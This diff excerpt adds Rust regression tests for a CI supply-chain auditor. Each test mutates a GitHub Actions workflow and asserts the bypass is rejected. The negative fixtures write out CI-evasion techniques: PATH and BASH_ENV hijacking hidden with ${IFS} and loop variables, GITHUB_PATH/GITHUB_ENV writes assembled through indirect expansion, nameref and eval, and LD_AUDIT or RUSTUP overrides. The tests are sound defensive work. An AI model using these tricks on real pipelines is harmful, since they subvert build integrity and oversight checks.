+    .enumerate()
+    {
+        let p = tmp_base.join(format!("r5_local_action_{i}"));
+        copy_fixture(&real_root, &p);
+        let action_dir = p.join(".github/actions/evil");
+        fs::create_dir_all(&action_dir).unwrap();
+        fs::write(action_dir.join("action.yml"), action_body).unwrap();
+        let mutated = ci_original.replacen(
+            install_step,
+            &format!("      - uses: ./.github/actions/evil\n{install_step}"),
+            1,
+        );
+        assert_ne!(mutated, ci_original, "local action mutation {i} did not apply");
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.iter().any(|e| e.contains("action.yml")),
+            "Round 5 local action bypass #{i} must be rejected naming the action file: {errs:#?}"
+        );
+    }
+
+    // validNB-1 POS: 양성 로컬 composite action과 리터럴 목적지 복사는 통과한다.
+    {
+        let p = tmp_base.join("r5_local_action_pos");
+        copy_fixture(&real_root, &p);
+        let action_dir = p.join(".github/actions/hello");
+        fs::create_dir_all(&action_dir).unwrap();
+        fs::write(
+            action_dir.join("action.yml"),
+            "name: Hello\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: echo hello\n",
+        )
+        .unwrap();
+        let benign = ci_original.replacen(
+            install_step,
+            &format!(
+                "      - uses: ./.github/actions/hello\n      - name: Copy readme\n        run: cp README.md /tmp/readme.md\n{install_step}"
+            ),
+            1,
+        );
+        assert_ne!(benign, ci_original);
+        fs::write(p.join(".github/workflows/ci.yml"), &benign).unwrap();
+        let e_pos = audit_supply_chain(&p);
+        assert!(
+            e_pos.is_empty(),
+            "benign local composite action and literal-destination copy must pass: {e_pos:#?}"
+        );
+    }
+
+    // validNB-2 NEG: for/select 루프 변수와 ${IFS} 단어 분리로 숨긴 간접 셸 변이.
+    for (i, bypass) in [
+        "for PATH in /tmp/fake; do :; done\n          klaw-gov supply-chain-check --root .",
+        "for BASH_ENV in /tmp/evil.sh; do :; done\n          klaw-gov supply-chain-check --root .",
+        "cd${IFS}/tmp\n          klaw-gov supply-chain-check --root .",
+        "cd$IFS/tmp\n          klaw-gov supply-chain-check --root .",
+        "printf${IFS}-v${IFS}PATH${IFS}/tmp/fake\n          klaw-gov supply-chain-check --root .",
+        "for${IFS}PATH${IFS}in${IFS}/tmp/fake; do :; done\n          klaw-gov supply-chain-check --root .",
+        "echo ${PATH:=/tmp/fake}\n          klaw-gov supply-chain-check --root .",
+    ]
+    .iter()
+    .enumerate()
+    {
+        let p = tmp_base.join(format!("r5_indirect_shell_{i}"));
+        copy_fixture(&real_root, &p);
+        let mutated = ci_original.replacen(supply_line, bypass, 1);
+        assert_ne!(mutated, ci_original, "indirect shell mutation {i} did not apply");
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.iter().any(|e| e.contains("standalone simple command"))
+                && errs
+                    .iter()
+                    .any(|e| e.contains("governance job must invoke `klaw-gov supply-chain-check`")),
+            "Round 5 indirect shell mutation #{i} `{bypass}` must be rejected: {errs:#?}"
+        );
+    }
+
+    // validNB-2 POS: 민감하지 않은 루프 변수는 통과한다.
+    {
+        let p = tmp_base.join("r5_loop_pos");
+        copy_fixture(&real_root, &p);
+        let benign = ci_original.replacen(
+            supply_line,
+            "for f in a b; do echo \"$f\"; done\n          klaw-gov supply-chain-check --root .",
+            1,
+        );
+        assert_ne!(benign, ci_original);
+        fs::write(p.join(".github/workflows/ci.yml"), &benign).unwrap();
+        let e_pos = audit_supply_chain(&p);
+        assert!(
+            e_pos.is_empty(),
+            "non-sensitive for-loop variable must pass: {e_pos:#?}"
+        );
+    }
+
+    // validNB-3 NEG: 조각 조립 + 간접 확장/nameref/변수 리다이렉션으로 숨긴
+    // GITHUB_PATH/GITHUB_ENV 쓰기는 앞 스텝에서도 즉시 거부한다.
+    for (i, prior_step) in [
+        "      - name: Indirect path\n        run: |\n          f=GITHUB_P\n          f+=ATH\n          echo /tmp/fake >> ${!f}\n",
+        "      - name: Indirect env\n        run: |\n          f=GITHUB_E\n          f+=NV\n          echo \"BASH_ENV=/tmp/evil.sh\" >> ${!f}\n",
+        "      - name: Nameref path\n        run: |\n          f=GITHUB_P\n          f+=ATH\n          declare -n r=$f\n          echo /tmp/fake >> $r\n",
+        "      - name: Variable redirect\n        run: echo /tmp/fake >> $TARGET_FILE\n",
+        "      - name: Eval assembled\n        run: |\n          f=GITHUB_P\n          f+=ATH\n          eval \"echo /tmp/fake >> \\$$f\"\n",
+    ]
+    .iter()
+    .enumerate()
+    {
+        let p = tmp_base.join(format!("r5_indirect_github_{i}"));
+        copy_fixture(&real_root, &p);
+        let mutated = ci_original.replacen(install_step, &format!("{prior_step}{install_step}"), 1);
+        assert_ne!(mutated, ci_original, "indirect github mutation {i} did not apply");
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.iter().any(|e| e.contains("ci.yml")),
+            "Round 5 indirect GITHUB_PATH/GITHUB_ENV bypass #{i} must be rejected: {errs:#?}"
+        );
+    }
+
+    // validNB-3 POS: 허용된 파일 명령(GITHUB_OUTPUT/GITHUB_STEP_SUMMARY) 쓰기는 통과한다.
+    {
+        let p = tmp_base.join("r5_github_pos");
+        copy_fixture(&real_root, &p);
+        let benign = ci_original.replacen(
+            install_step,
+            &format!(
+                "      - name: Summary\n        run: |\n          echo ok >> $GITHUB_STEP_SUMMARY\n          echo \"result=ok\" >> $GITHUB_OUTPUT\n{install_step}"
+            ),
+            1,
+        );
+        assert_ne!(benign, ci_original);
+        fs::write(p.join(".github/workflows/ci.yml"), &benign).unwrap();
+        let e_pos = audit_supply_chain(&p);
+        assert!(
+            e_pos.is_empty(),
+            "GITHUB_OUTPUT/GITHUB_STEP_SUMMARY writes must pass: {e_pos:#?}"
+        );
+    }
+
+    // validNB-4 NEG: LD_AUDIT/RUSTUP_HOME/RUSTUP_TOOLCHAIN 접두 대입·env 덮어쓰기.
+    for (i, mutated) in [
+        ci_original.replacen(
+            supply_line,
+            "LD_AUDIT=/tmp/evil.so klaw-gov supply-chain-check --root .",
+            1,
+        ),
+        ci_original.replacen(
+            supply_line,
+            "LD_AUDIT=/tmp/evil.so\n          klaw-gov supply-chain-check --root .",
+            1,
+        ),
+        ci_original.replacen(
+            "      - name: Run governance checks\n",
+            "      - name: Run governance checks\n        env:\n          LD_AUDIT: /tmp/evil.so\n",
+            1,
+        ),
+        ci_original.replacen(
+            "      - name: Run governance checks\n",
+            "      - name: Run governance checks\n        env: { RUSTUP_TOOLCHAIN: evil }\n",
+            1,
+        ),
+        ci_original.replacen(
+            install_step,
+            "      - name: Install klaw-gov\n        env:\n          RUSTUP_HOME: /tmp/fake-rustup\n",
+            1,
+        ),
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        assert_ne!(mutated, ci_original, "sensitive env mutation {i} did not apply");
+        let p = tmp_base.join(format!("r5_sensitive_env_{i}"));
+        copy_fixture(&real_root, &p);
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            !errs.is_empty(),
+            "Round 5 sensitive env bypass #{i} must be rejected: {errs:#?}"
+        );
+    }
+
+    // validNB-4 POS: 민감하지 않은 env 덮어쓰기는 통과한다.
+    {
+        let p = tmp_base.join("r5_sensitive_env_pos");
+        copy_fixture(&real_root, &p);
+        let benign = ci_original.replacen(
+            "      - name: Run governance checks\n",
+            "      - name: Run governance checks\n        env:\n          RUST_BACKTRACE: \"1\"\n          CARGO_TERM_COLOR: always\n",
+            1,
+        );
+        assert_ne!(benign, ci_original);
+        fs::write(p.join(".github/workflows/ci.yml"), &benign).unwrap();
+        let e_pos = audit_supply_chain(&p);
+        assert!(
+            e_pos.is_empty(),
+            "non-sensitive env overrides must pass: {e_pos:#?}"
         );
     }
 
